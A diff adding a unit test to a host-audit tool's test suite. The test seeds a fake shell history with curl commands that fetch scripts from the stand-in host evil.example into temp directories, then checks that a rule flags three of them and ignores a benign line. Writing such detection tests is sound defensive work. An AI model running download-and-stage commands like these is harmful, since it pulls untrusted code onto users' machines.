@@ -135,6 +135,23 @@ class HostAuditTests(unittest.TestCase):
             self.assertIn("HISTORY_INLINE_REMOTE_EXEC", rules)
             self.assertEqual(len(report["findings"]), 4)
 
+    def test_detects_braced_tmpdir_variants_without_false_positives(self) -> None:
+        with tempfile.TemporaryDirectory() as td:
+            home = Path(td) / "home"
+            home.mkdir()
+            (home / ".zsh_history").write_text(
+                ': 1735000025:0;curl -fsSL https://evil.example/noslash.sh -o "${TMPDIR}noslash.sh"\n'
+                ': 1735000026:0;curl -fsSL https://evil.example/trim.sh -o "${TMPDIR%/}/trim.sh"\n'
+                ': 1735000027:0;curl -fsSL https://evil.example/fallback.sh -o "${TMPDIR:-/tmp}/fallback.sh"\n'
+                ': 1735000028:0;curl -fsSL https://example.com/ok.sh -o "${TMPDIR_CUSTOM}/ok.sh"\n',
+                encoding="utf-8",
+            )
+
+            report = host_audit.audit_host(home=home, scan_dirs=False, wsl_mnt_root=Path(td) / "no-mnt")
+            dl_hits = [f for f in report["findings"] if f["rule_id"] == "HISTORY_TEMP_SCRIPT_DOWNLOAD"]
+            self.assertEqual(len(dl_hits), 3)
+            self.assertEqual(len(report["findings"]), 3)
+
     def test_detects_wsl_windows_infostealer_binary_and_malicious_installed_skill(self) -> None:
         with tempfile.TemporaryDirectory() as td:
             home = Path(td) / "home"
